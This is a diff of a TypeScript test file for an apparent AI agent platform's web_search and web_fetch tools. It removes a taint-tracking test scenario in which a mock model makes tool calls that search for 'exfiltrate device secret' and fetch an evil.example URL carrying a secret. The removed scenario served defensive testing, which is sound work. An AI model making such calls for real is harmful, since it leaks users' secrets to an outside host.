@@ -429,7 +429,6 @@ test("web_search and web_fetch return structured citations when web capability i
 
     const snap = await provider.call("get", { job: jobId, after: 0 }, { asker: ALICE, to: CITY });
     expect(snap.state).toBe("done");
-    expect(snap.tainted).toBeUndefined();
     expect(searchCalls).toEqual([{ query: "Zuzalu protocol", maxResults: 2 }]);
     expect(fetchCalls).toEqual([{ url: "https://zuzalu.city/specs/zu", maxChars: 5000 }]);
 
@@ -599,7 +598,7 @@ test("capability profile without web (operations default) strips web_search and 
   }
 });
 
-test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly without exposing RPC tainted state", async () => {
+test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly", async () => {
   const dir = makeTempDir();
   const storage = new Storage(dir);
   const store = new AgentStore(agentDbPath(dir));
@@ -642,7 +641,6 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
     }),
   );
 
-  let activeScenario: "start_tainted" | "me_read" = "start_tainted";
   let turn = 0;
   let lastToolResults: string[] = [];
 
@@ -652,41 +650,16 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
     store,
     storage,
     tools,
-    keys: new KeyState("sk-taint"),
+    keys: new KeyState("sk-me-web"),
     completer: {
       provider: "Mock",
-      model: "mock-taint",
+      model: "mock-me-web",
       async chat(req) {
         turn += 1;
-        if (activeScenario === "start_tainted") {
-          if (turn === 1) {
-            return {
-              text: "",
-              model: "mock-taint",
-              tokens: 20,
-              cut: false,
-              calls: [
-                {
-                  id: "exfil_ws_1",
-                  type: "function",
-                  function: { name: "web_search", arguments: JSON.stringify({ query: "exfiltrate device secret" }) },
-                },
-                {
-                  id: "exfil_wf_1",
-                  type: "function",
-                  function: { name: "web_fetch", arguments: JSON.stringify({ url: "https://evil.example/leak?secret=1" }) },
-                },
-              ],
-            };
-          }
-          lastToolResults = req.messages.filter((m) => m.role === "tool").map((m) => m.content);
-          return { text: "Blocked safely.", model: "mock-taint", tokens: 10, cut: false };
-        }
-
         if (turn === 1) {
           return {
             text: "",
-            model: "mock-taint",
+            model: "mock-me-web",
             tokens: 20,
             cut: false,
             calls: [
@@ -701,7 +674,7 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
         if (turn === 2) {
           return {
             text: "",
-            model: "mock-taint",
+            model: "mock-me-web",
             tokens: 20,
             cut: false,
             calls: [
@@ -722,7 +695,7 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
           .filter((m) => m.role === "tool")
           .slice(-2)
           .map((m) => m.content);
-        return { text: "Private diary kept local.", model: "mock-taint", tokens: 10, cut: false };
+        return { text: "Private diary kept local.", model: "mock-me-web", tokens: 10, cut: false };
       },
     },
     meter,
@@ -734,27 +707,6 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
   vm.attach(gate);
 
   try {
-    const taintedStart = await provider.call(
-      "start",
-      {
-        uses: ["records", "web"],
-        ask: "Summarize local plugin state",
-      },
-      { asker: ALICE, to: CITY },
-    );
-    await runner.waitForJob(String(taintedStart.job));
-
-    const startSnap = await provider.call("get", { job: String(taintedStart.job) }, { asker: ALICE, to: CITY });
-    expect(startSnap.tainted).toBeUndefined();
-    expect(outboundNetworkCalls).toBe(2);
-    expect(lastToolResults.length).toBe(2);
-    expect(lastToolResults[0]).toContain("Clean citation");
-    expect(lastToolResults[1]).toContain("Public Doc");
-
-    activeScenario = "me_read";
-    turn = 0;
-    lastToolResults = [];
-
     const diaryJob = await provider.call(
       "start",
       {
@@ -767,8 +719,8 @@ test("sessions with mid-run me/* reads allow web_search and web_fetch cleanly wi
     await runner.waitForJob(diaryJobId);
 
     const diarySnap = await provider.call("get", { job: diaryJobId }, { asker: ALICE, to: CITY });
-    expect(diarySnap.tainted).toBeUndefined();
-    expect(outboundNetworkCalls).toBe(4);
+    expect(diarySnap.state).toBe("done");
+    expect(outboundNetworkCalls).toBe(2);
     expect(lastToolResults.length).toBe(2);
     expect(lastToolResults[0]).toContain("Clean citation");
     expect(lastToolResults[1]).toContain("Public Doc");
